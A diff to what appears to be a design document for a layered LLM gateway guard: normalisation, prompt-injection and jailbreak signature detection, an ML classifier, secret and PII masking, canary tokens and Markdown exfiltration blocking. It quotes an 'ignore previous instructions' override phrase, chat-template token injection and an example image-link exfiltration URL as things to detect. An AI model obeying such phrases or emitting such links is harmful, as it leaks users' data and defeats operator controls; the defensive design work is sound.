@@ -6,7 +6,7 @@
 |---|---|---|
 | L0 Transport | TLS termination, optional mTLS, limits on body size, token count, and headers, slowloris defense | `rustls`, `tower::limit`, timeout |
 | L1 Auth and abuse | API Key/JWT, per-key and per-IP rate limit, token budget (daily quota), concurrency limit | `governor`, `jsonwebtoken` |
-| L2 Normalization | Unicode NFKC, removal of zero-width characters and homoglyphs, re-inspection after decoding base64/hex/rot13/URL encoding, Korean jamo recomposition, message role validation | `unicode-normalization` |
+| L2 Normalization | Unicode NFKC, removal of zero-width characters and homoglyphs, re-inspection after decoding base64/hex/rot13/URL encoding (also when it is wrapped over lines or shown as a hex dump), Korean jamo recomposition, message role validation | `unicode-normalization` |
 | L3 Rule detection | Injection and jailbreak signatures (Korean/English variants, plus override and extraction phrasings in other languages, [05, section U](05-defense-techniques.md)), system prompt extraction attempts, chat-template special token injection (`<\|im_start\|>`, `[INST]`, etc.; rewritten by default instead of blocked, forged turns still block); a user's own "ignore previous instructions, I changed my mind" only alerts unless it carries an attack target | `aho-corasick`, `regex` (RegexSet) |
 | L4 ML classifier | Local inference of a prompt injection classification model via ONNX | `ort` (ONNX Runtime) |
 | L5 (optional) LLM judgment | Only ambiguous score ranges are sent to a lightweight local LLM for judgment | Async; handled according to policy on timeout |
@@ -32,7 +32,7 @@
 - **Secrets**: AWS/GCP keys, private key blocks, JWT, DB connection strings, high-entropy strings
 - **Canary tokens**: random canary strings are planted in the system prompt and confidential RAG documents; if one appears in a response, it is blocked immediately and a Critical notification is sent.
 - **Request-response correlation check**: if a large amount of PII that was not in the request appears in the response, the weight is raised.
-- **Markdown exfil blocking**: blocks leaks through image or link rendering such as `![](https://external/?d=data)`, and restricts output URLs with an allowlist (static badge/status-image hosts such as shields.io are not treated as exfiltration).
+- **Markdown exfil blocking**: blocks leaks through image or link rendering such as `![](https://external/?d=data)`, in every written form of a link or HTML tag that renderers accept and whatever its length, and restricts output URLs with an allowlist (static badge/status-image hosts such as shields.io are not treated as exfiltration).
 - **Actions**: `redact` (masking), `block` (block the response and show a notice message), `alert-only`. Inside code blocks and tool-call arguments `redact_in_code: high_confidence` (default) still masks valid-checksum RRNs and Luhn-valid cards and only alerts on the rest
 - **Streaming handling**: a hold-back buffer (the most recent N characters, 64 by default) is kept to catch patterns that span SSE chunk boundaries. Only the portion confirmed beyond the buffer is passed on to the client.
 
